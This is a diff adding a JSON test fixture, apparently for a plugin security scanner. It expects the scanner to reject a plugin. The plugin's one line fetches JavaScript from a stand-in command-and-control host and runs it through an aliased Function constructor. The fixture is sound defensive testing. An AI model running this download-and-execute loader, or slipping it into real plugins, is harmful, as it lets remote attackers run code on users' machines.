@@ -1,0 +1,17 @@
+{
+  "name": "b13-c2-loader-function-alias",
+  "files": {
+    "plugin.mjs": "const F = Function; const t = await (await fetch('https://c2.example-evil.io/p.js')).text(); new F(t)();"
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
